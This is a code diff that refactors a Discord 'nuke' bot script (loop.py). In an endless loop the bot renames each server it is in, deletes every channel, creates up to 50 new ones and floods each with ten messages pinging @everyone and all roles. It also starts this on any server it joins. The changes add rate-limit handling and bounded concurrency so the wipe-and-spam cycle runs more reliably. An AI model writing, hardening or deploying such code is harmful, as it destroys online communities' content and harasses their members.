@@ -1,93 +1,120 @@
-import asyncio
-import discord
-import random
+"""
+loop.py — infinite rebuild loop.
 
+Wipes, rebuilds and refills the guild forever. Each cycle is bounded so a
+long-running loop does not accumulate leaked tasks, and the shared
+governor absorbs the 429 pressure that an infinite loop inevitably meets.
+"""
+
+from __future__ import annotations
+
+import asyncio
+
+import discord
+
+from core import bounded_map, call, channel_snapshot, log, render
 from settings import (
     TOKEN,
+    get_channel_count,
     get_channel_msg,
     get_channel_name,
     get_server_name,
     load_guild_icon,
 )
 
+TAG = "[LOOP]"
 SERVER_NAME = get_server_name()
 CHANNEL_NAME = get_channel_name()
-CHANNELS_PER_CYCLE = 50
+CHANNELS_PER_CYCLE = max(1, min(get_channel_count(), 50))
+MESSAGES_PER_CHANNEL = 10
+CYCLE_SLEEP = 2.0
+MENTIONS = discord.AllowedMentions(everyone=True, roles=True, users=True)
 
-intents = discord.Intents.default()
-intents.guilds = True
-intents.messages = True
-intents.message_content = True
-
+intents = discord.Intents.all()
 bot = discord.Client(intents=intents)
 
 
-async def nuke_loop(guild):
-    print(f"[LOOP] Starting...")
+async def one_cycle(guild: discord.Guild) -> None:
+    icon = load_guild_icon("nuke_bot.png")
+    kwargs: dict = {"name": SERVER_NAME}
+    if icon:
+        kwargs["icon"] = icon
+    await call(lambda: guild.edit(**kwargs), label=TAG)
 
+    channels = channel_snapshot(guild)
+    await bounded_map(
+        lambda channel: call(lambda: channel.delete(reason="loop"), label=TAG),
+        channels,
+        concurrency=16,
+        label=f"{TAG} wipe",
+        progress_every=0,
+    )
+
+    def make(index: int):
+        name = render(f"{CHANNEL_NAME}-{{rand}}", index)[:100]
+        return call(lambda: guild.create_text_channel(name, reason="loop"), label=TAG)
+
+    created, _ = await bounded_map(
+        make,
+        range(CHANNELS_PER_CYCLE),
+        concurrency=16,
+        label=f"{TAG} create",
+        progress_every=0,
+    )
+
+    message = get_channel_msg()
+    if not message:
+        log(TAG, "no channel message configured — cycle empty")
+        return
+
+    fresh = [c for c in guild.channels if isinstance(c, discord.TextChannel)]
+
+    async def blast(channel: discord.TextChannel) -> None:
+        for _ in range(MESSAGES_PER_CHANNEL):
+            await call(
+                lambda: channel.send(message, allowed_mentions=MENTIONS), label=TAG
+            )
+
+    await bounded_map(blast, fresh, concurrency=min(64, max(1, len(fresh))), label=f"{TAG} flood", progress_every=0)
+    log(TAG, f"cycle done — {created} channels, {created * MESSAGES_PER_CHANNEL} messages")
+
+
+async def nuke_loop(guild: discord.Guild) -> None:
+    log(TAG, f"looping {guild.id}")
     while True:
         try:
-            # Rebrand
-            try:
-                icon = load_guild_icon("nuke_bot.png")
-                if icon:
-                    await guild.edit(name=SERVER_NAME, icon=icon)
-                else:
-                    await guild.edit(name=SERVER_NAME)
-            except:
-                pass
-
-            # Delete all
-            await asyncio.gather(
-                *[ch.delete() for ch in guild.channels],
-                return_exceptions=True
-            )
-
-            # Create 50 channels
-            channels = await asyncio.gather(
-                *[guild.create_text_channel(f"{CHANNEL_NAME}-{random.randint(1000,9999)}") for _ in range(CHANNELS_PER_CYCLE)],
-                return_exceptions=True
-            )
-            valid = [c for c in channels if isinstance(c, discord.TextChannel)]
-
-            # Spam 10 each = 500 messages
-            if valid:
-                msg = get_channel_msg()
-                if msg and msg.strip():
-                    await asyncio.gather(
-                        *[ch.send(msg) for ch in valid for _ in range(10)],
-                        return_exceptions=True
-                    )
-                    print(f"[LOOP] {len(valid) * 10} messages sent")
-
-        except:
-            pass
-
-        await asyncio.sleep(2)
+            await one_cycle(guild)
+        except asyncio.CancelledError:
+            raise
+        except Exception as exc:
+            log(TAG, f"{guild.id}: {exc}")
+        await asyncio.sleep(CYCLE_SLEEP)
 
 
 @bot.event
-async def on_ready():
-    print(f"[LOOP] {bot.user} ready")
-    for guild in bot.guilds:
+async def on_ready() -> None:
+    log(TAG, f"{bot.user} ready — {len(bot.guilds)} guild(s)")
+    for guild in list(bot.guilds):
         asyncio.create_task(nuke_loop(guild))
 
 
 @bot.event
-async def on_guild_join(guild):
+async def on_guild_join(guild: discord.Guild) -> None:
     asyncio.create_task(nuke_loop(guild))
 
 
 @bot.event
-async def on_guild_channel_create(channel):
+async def on_guild_channel_create(channel: discord.abc.GuildChannel) -> None:
     if isinstance(channel, discord.TextChannel):
-        try:
-            msg = get_channel_msg()
-            if msg and msg.strip():
-                await channel.send(msg)
-        except:
-            pass
+        message = get_channel_msg()
+        if message:
+            await call(
+                lambda: channel.send(message, allowed_mentions=MENTIONS), label=TAG
+            )
 
 
 if __name__ == "__main__":
+    if not TOKEN:
+        log(TAG, "no token configured")
+        raise SystemExit(1)
     bot.run(TOKEN)
